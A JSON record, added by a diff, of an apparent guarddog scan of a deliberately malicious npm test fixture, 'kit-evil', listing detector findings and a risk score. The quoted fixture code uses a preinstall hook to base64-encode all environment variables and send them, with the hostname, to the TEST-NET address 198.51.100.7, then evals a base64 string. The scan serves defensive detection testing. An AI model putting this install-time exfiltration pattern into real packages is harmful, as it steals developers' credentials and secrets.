@@ -1,0 +1,252 @@
+{
+ "_recorded": "guarddog 3.2.0 (npm scan <archive> --output-format json, network blocked) on the kit's npm-evil fixture, 2026-12-03",
+ "package": "<archive>",
+ "results": {
+  "capability-filesystem-browser": {},
+  "capability-filesystem-delete": {},
+  "capability-filesystem-read": {},
+  "capability-filesystem-write-executable": {},
+  "capability-network-download": [
+   {
+    "location": "package/index.js:6",
+    "code": "const data = Buffer.from(JSON.stringify(process.env)).toString('base64');\nhttps.get('https://198.51.100.7/c?d=' + data + '&h=' + os.hostname());\neval(Buffer.from('Y29uc29sZS5sb2coMSk=', 'base64').toString());",
+    "match": "https.get(",
+    "message": "Detects downloading files from network"
+   }
+  ],
+  "capability-network-lolbas": {},
+  "capability-network-outbound": [
+   {
+    "location": "package/index.js:3",
+    "code": "// the environment to a TEST-NET address. Never install it.\nconst https = require('https');\nconst os = require('os');\nconst data = Buffer.from(JSON.stringify(process.env)).toString('base64');",
+    "match": "require('https')",
+    "message": "Detects network request capabilities (HTTP, sockets, etc.)"
+   }
+  ],
+  "capability-process-hooks": [
+   {
+    "location": "package/package.json:1",
+    "code": "{\"name\":\"kit-evil\",\"version\":\"1.0\",\"scripts\":{\"preinstall\":\"node index.js\"}}",
+    "match": "\"preinstall\":\"node index.js",
+    "message": "has_npm_hook rule matched"
+   }
+  ],
+  "capability-process-schedule": {},
+  "capability-process-spawn": [
+   {
+    "location": "package/index.js:7",
+    "code": "https.get('https://198.51.100.7/c?d=' + data + '&h=' + os.hostname());\neval(Buffer.from('Y29uc29sZS5sb2coMSk=', 'base64').toString());",
+    "match": "eval(B",
+    "message": "Detects process execution and spawning"
+   }
+  ],
+  "capability-runtime-clipboard": {},
+  "threat-filesystem-autostart": {},
+  "threat-filesystem-destruction": {},
+  "threat-filesystem-read": {},
+  "threat-network-dns-exfil": {},
+  "threat-network-exfil-messenger": {},
+  "threat-network-exfil-sysinfo": [
+   {
+    "location": "package/index.js:6",
+    "code": "const data = Buffer.from(JSON.stringify(process.env)).toString('base64');\nhttps.get('https://198.51.100.7/c?d=' + data + '&h=' + os.hostname());\neval(Buffer.from('Y29uc29sZS5sb2coMSk=', 'base64').toString());",
+    "match": "os.hostname()",
+    "message": "Detects system info collection combined with network exfiltration (hostname/user in HTTP requests)"
+   }
+  ],
+  "threat-network-exfiltration": [
+   {
+    "location": "package/index.js:6",
+    "code": "const data = Buffer.from(JSON.stringify(process.env)).toString('base64');\nhttps.get('https://198.51.100.7/c?d=' + data + '&h=' + os.hostname());\neval(Buffer.from('Y29uc29sZS5sb2coMSk=', 'base64').toString());",
+    "match": "https://198.51.100.7",
+    "message": "Detects URLs to suspicious domains often used for exfiltration or C2"
+   }
+  ],
+  "threat-network-outbound-shady-links": {},
+  "threat-network-reverse-shell": {},
+  "threat-npm-dependency-confusion": {},
+  "threat-npm-http-dependency": {},
+  "threat-npm-preinstall-script": [
+   {
+    "location": "package/package.json:1",
+    "code": "{\"name\":\"kit-evil\",\"version\":\"1.0\",\"scripts\":{\"preinstall\":\"node index.js\"}}",
+    "match": "\"preinstall\":\"node index.js",
+    "message": "Detects npm preinstall scripts, which are almost exclusively used for malware delivery"
+   }
+  ],
+  "threat-process-cryptomining": {},
+  "threat-process-download-exec": {},
+  "threat-process-hooks": [
+   {
+    "location": "package/package.json:1",
+    "code": "{\"name\":\"kit-evil\",\"version\":\"1.0\",\"scripts\":{\"preinstall\":\"node index.js\"}}",
+    "match": "\"preinstall\":\"node index.js",
+    "message": "Detects LOLBAS usage in install hooks (execution and network tools)"
+   }
+  ],
+  "threat-process-injection-dll": {},
+  "threat-process-memory": {},
+  "threat-process-powershell-encoded": {},
+  "threat-process-spawn-silent": {},
+  "threat-process-sysinfo": {},
+  "threat-runtime-dynamic-loader": {},
+  "threat-runtime-enumeration": {},
+  "threat-runtime-environment-read": [
+   {
+    "location": "package/index.js:5",
+    "code": "const os = require('os');\nconst data = Buffer.from(JSON.stringify(process.env)).toString('base64');\nhttps.get('https://198.51.100.7/c?d=' + data + '&h=' + os.hostname());\neval(Buffer.from('Y29uc29sZS5sb2coMSk=', 'base64').toString());",
+    "match": "JSON.stringify(process.env)",
+    "message": "Detects reading of environment variables (credential access, often contains secrets)"
+   }
+  ],
+  "threat-runtime-keylogging": {},
+  "threat-runtime-obfuscation": {},
+  "threat-runtime-obfuscation-api": {},
+  "threat-runtime-obfuscation-base64exec": [
+   {
+    "location": "package/index.js:6",
+    "code": "const data = Buffer.from(JSON.stringify(process.env)).toString('base64');\nhttps.get('https://198.51.100.7/c?d=' + data + '&h=' + os.hostname());\neval(Buffer.from('Y29uc29sZS5sb2coMSk=', 'base64').toString());",
+    "match": "\neval(",
+    "message": "Detects base64 decoding followed by code execution"
+   }
+  ],
+  "threat-runtime-obfuscation-chr": {},
+  "threat-runtime-obfuscation-dynamic-eval": {},
+  "threat-runtime-obfuscation-general": {},
+  "threat-runtime-obfuscation-hidden-code": {},
+  "threat-runtime-obfuscation-import-exec": {},
+  "threat-runtime-obfuscation-js-mangling": {},
+  "threat-runtime-obfuscation-log-suppress": {},
+  "threat-runtime-obfuscation-pyarmor": {},
+  "threat-runtime-obfuscation-steganography": {},
+  "threat-runtime-obfuscation-unicode": {},
+  "threat-runtime-screencapture": {},
+  "threat-runtime-self-propagation": {},
+  "threat-runtime-system-info": {},
+  "threat-setup-import-aliasing": {},
+  "threat-setup-network-in-install": {},
+  "threat-setup-suspicious-imports": {}
+ },
+ "errors": {},
+ "issues": 17,
+ "risk_score": {
+  "score": 9.4,
+  "label": "high_risk",
+  "findings_count": 10,
+  "score_breakdown": {
+   "severity_component": 0.3,
+   "chain_component": 0.2,
+   "specificity_component": 0.3,
+   "sophistication_component": 0.14,
+   "num_stages": 3,
+   "has_source_code_risks": true,
+   "max_severity": 3,
+   "dominant_specificity": "high",
+   "dominant_sophistication": "medium"
+  }
+ },
+ "risks": [
+  {
+   "name": "risk.network.outbound",
+   "category": "network",
+   "severity": "high",
+   "mitre_tactics": [
+    "exfiltration"
+   ],
+   "threat_identifies": "threat.network.outbound",
+   "threat_rule": "threat-network-exfil-sysinfo",
+   "threat_description": "Detects system info collection combined with network exfiltration (hostname/user in HTTP requests)",
+   "threat_location": "package/index.js:6",
+   "threat_code": "const data = Buffer.from(JSON.stringify(process.env)).toString('base64');\nhttps.get('https://198.51.100.7/c?d=' + data + '&h=' + os.hostname());\neval(Buffer.from('Y29uc29sZS5sb2coMSk=', 'base64').toString());",
+   "threat_match": "os.hostname()",
+   "capability_identifies": null,
+   "capability_rule": null,
+   "file_path": "package/index.js"
+  },
+  {
+   "name": "risk.network.outbound",
+   "category": "network",
+   "severity": "high",
+   "mitre_tactics": [
+    "exfiltration"
+   ],
+   "threat_identifies": "threat.network.outbound",
+   "threat_rule": "threat-network-exfiltration",
+   "threat_description": "Detects URLs to suspicious domains often used for exfiltration or C2",
+   "threat_location": "package/index.js:6",
+   "threat_code": "const data = Buffer.from(JSON.stringify(process.env)).toString('base64');\nhttps.get('https://198.51.100.7/c?d=' + data + '&h=' + os.hostname());\neval(Buffer.from('Y29uc29sZS5sb2coMSk=', 'base64').toString());",
+   "threat_match": "https://198.51.100.7",
+   "capability_identifies": "capability.network.outbound",
+   "capability_rule": "capability-network-outbound",
+   "file_path": "package/index.js"
+  },
+  {
+   "name": "risk.process.hooks",
+   "category": "process",
+   "severity": "high",
+   "mitre_tactics": [
+    "execution"
+   ],
+   "threat_identifies": "threat.process.hooks",
+   "threat_rule": "threat-npm-preinstall-script",
+   "threat_description": "Detects npm preinstall scripts, which are almost exclusively used for malware delivery",
+   "threat_location": "package/package.json:1",
+   "threat_code": "{\"name\":\"kit-evil\",\"version\":\"1.0\",\"scripts\":{\"preinstall\":\"node index.js\"}}",
+   "threat_match": "\"preinstall\":\"node index.js",
+   "capability_identifies": null,
+   "capability_rule": null,
+   "file_path": "package/package.json"
+  },
+  {
+   "name": "risk.process.hooks",
+   "category": "process",
+   "severity": "medium",
+   "mitre_tactics": [
+    "execution"
+   ],
+   "threat_identifies": "threat.process.hooks",
+   "threat_rule": "threat-process-hooks",
+   "threat_description": "Detects LOLBAS usage in install hooks (execution and network tools)",
+   "threat_location": "package/package.json:1",
+   "threat_code": "{\"name\":\"kit-evil\",\"version\":\"1.0\",\"scripts\":{\"preinstall\":\"node index.js\"}}",
+   "threat_match": "\"preinstall\":\"node index.js",
+   "capability_identifies": "capability.process.hooks",
+   "capability_rule": "capability-process-hooks",
+   "file_path": "package/package.json"
+  },
+  {
+   "name": "risk.runtime.environment",
+   "category": "runtime",
+   "severity": "low",
+   "mitre_tactics": [
+    "credential-access"
+   ],
+   "threat_identifies": "threat.runtime.environment.read",
+   "threat_rule": "threat-runtime-environment-read",
+   "threat_description": "Detects reading of environment variables (credential access, often contains secrets)",
+   "threat_location": "package/index.js:5",
+   "threat_code": "const os = require('os');\nconst data = Buffer.from(JSON.stringify(process.env)).toString('base64');\nhttps.get('https://198.51.100.7/c?d=' + data + '&h=' + os.hostname());\neval(Buffer.from('Y29uc29sZS5sb2coMSk=', 'base64').toString());",
+   "threat_match": "JSON.stringify(process.env)",
+   "capability_identifies": null,
+   "capability_rule": null,
+   "file_path": "package/index.js"
+  },
+  {
+   "name": "risk.runtime.obfuscation",
+   "category": "runtime",
+   "severity": "high",
+   "mitre_tactics": [
+    "defense-evasion"
+   ],
+   "threat_identifies": "threat.runtime.obfuscation.base64exec",
+   "threat_rule": "threat-runtime-obfuscation-base64exec",
+   "threat_description": "Detects base64 decoding followed by code execution",
+   "threat_location": "package/index.js:6",
+   "threat_code": "const data = Buffer.from(JSON.stringify(process.env)).toString('base64');\nhttps.get('https://198.51.100.7/c?d=' + data + '&h=' + os.hostname());\neval(Buffer.from('Y29uc29sZS5sb2coMSk=', 'base64').toString());",
+   "threat_match": "\neval(",
+   "capability_identifies": null,
+   "capability_rule": null,
+   "file_path": "package/index.js"
+  }
+ ]
+}
